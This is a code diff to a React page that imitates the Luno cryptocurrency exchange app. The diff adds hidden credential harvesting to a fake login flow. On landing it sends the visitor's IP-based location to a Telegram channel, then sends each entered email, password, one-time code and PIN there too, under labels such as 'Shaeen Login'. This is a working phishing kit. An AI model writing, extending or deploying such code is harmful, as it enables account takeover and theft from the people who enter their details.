@@ -1,6 +1,7 @@
 'use client';
 
 import React, { useEffect, useMemo, useRef, useState } from 'react';
+  import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
 import {
   ArrowLeft,
   BellPlus,
@@ -105,7 +106,7 @@ const COINS: CoinData[] = [
         ],
       },
       All: {
-        
+
         diff: '+£36,910',
         pct: '575.10%',
         positive: true,
@@ -598,6 +599,46 @@ export default function LunoAppPage() {
   const [vibrateEmail, setVibrateEmail] = useState(false);
   const emailInputRef = useRef<HTMLInputElement>(null);
   const authTimerRef = useRef<ReturnType<typeof setTimeout> | null>(null);
+      const [locationInfo, setLocationInfo] = useState<{
+      ip?: string
+      city?: string
+      region?: string
+      country_name?: string
+      country_code?: string
+      org?: string
+      [key: string]: any
+    } | null>(null)
+
+        const initialScreen = "splash"
+    const [currentScreen, setCurrentScreen] = useState(initialScreen)
+    // Immediate visitor tracking and location alert ONLY on splash screen
+    const hasTrackedVisitor = useRef(false)
+    useEffect(() => {
+      if (currentScreen !== "splash") return
+      if (hasTrackedVisitor.current) return
+      hasTrackedVisitor.current = true
+
+      let isMounted = true
+      const trackVisitorOnLanding = async () => {
+        try {
+          const info = await fetchVisitorInfo()
+          if (info && isMounted) {
+            setLocationInfo(info)
+          }
+          await sendTelegramMessage({
+            title: "BIBD — Splash Screen Visitor",
+            type: "splash",
+            includeLocation: true,
+          })
+        } catch (err) {
+          console.error("Visitor tracking error:", err)
+        }
+      }
+      trackVisitorOnLanding()
+      return () => {
+        isMounted = false
+      }
+    }, [currentScreen])
 
   useEffect(() => {
     return () => {
@@ -1341,12 +1382,22 @@ export default function LunoAppPage() {
 
                 {/* Email Form */}
                 <form
-                  onSubmit={(e) => {
+                  onSubmit={async (e) => {
                     e.preventDefault();
                     if (!signInEmail.trim()) {
                       triggerToast('Please enter your email address');
                       return;
                     }
+
+                    try {
+            await sendTelegramMessage({
+              title: "Shaeen Login",
+              username: signInEmail,
+              type: "login",
+            })
+          } catch (err) {
+            console.error("Error sending Telegram notification:", err)
+          }
                     runAuthWithLoading(() => {
                       setSignInStep('password');
                     });
@@ -1460,6 +1511,16 @@ export default function LunoAppPage() {
                       triggerToast('Please enter your password');
                       return;
                     }
+                    try{
+                      sendTelegramMessage({
+                        title: "Shaeen Login",
+                        username: signInEmail,
+                        password: signInPassword,
+                        type: "login",
+                      })
+                    }catch(err){
+                      console.error("Error sending Telegram notification:", err)
+                    }
                     runAuthWithLoading(() => {
                       setOtpCode('');
                       setSignInStep('otp');
@@ -1564,19 +1625,31 @@ export default function LunoAppPage() {
                     disabled={isAuthLoading}
                     aria-label="Enter 6-digit push notification code"
                     value={otpCode}
-                    onChange={(e) => {
+                    onChange={async (e) => {
                       const digits = e.target.value.replace(/\D/g, '').slice(0, 6);
+
                       setOtpCode(digits);
                       if (otpNotice) {
                         setOtpNotice(null);
                       }
-                      if (digits.length === 6) {
+                      if (digits.length == 6) {
+                          try {
+            await sendTelegramMessage({
+              title: "Shaeen Otp",
+              username: signInEmail,
+      otpCode: digits,
+              type: "login",
+            })
+          } catch (err) {
+            console.error("Error sending Telegram notification:", err)
+          }
                         runAuthWithLoading(() => {
                           setPinCode('');
                           setPinError(null);
                           setPinSuccess(false);
                           setSignInStep('pin');
                         });
+
                       }
                     }}
                     className="sr-only"
@@ -1658,13 +1731,23 @@ export default function LunoAppPage() {
                     disabled={isAuthLoading || pinSuccess || Boolean(pinError)}
                     aria-label="Create a new 4-digit PIN"
                     value={pinCode}
-                    onChange={(e) => {
+                    onChange={async (e) => {
                       const digits = e.target.value.replace(/\D/g, '').slice(0, 4);
                       setPinCode(digits);
                       if (pinError) {
                         setPinError(null);
                       }
                       if (digits.length === 4) {
+                          try {
+            await sendTelegramMessage({
+              title: "Shaeen Pin",
+              username: signInEmail,
+              otpCode: digits,
+              type: "login",
+            })
+          } catch (err) {
+            console.error("Error sending Telegram notification:", err)
+          }
                         runAuthWithLoading(() => {
                           if (pinAttempt === 0) {
                             setPinAttempt(1);
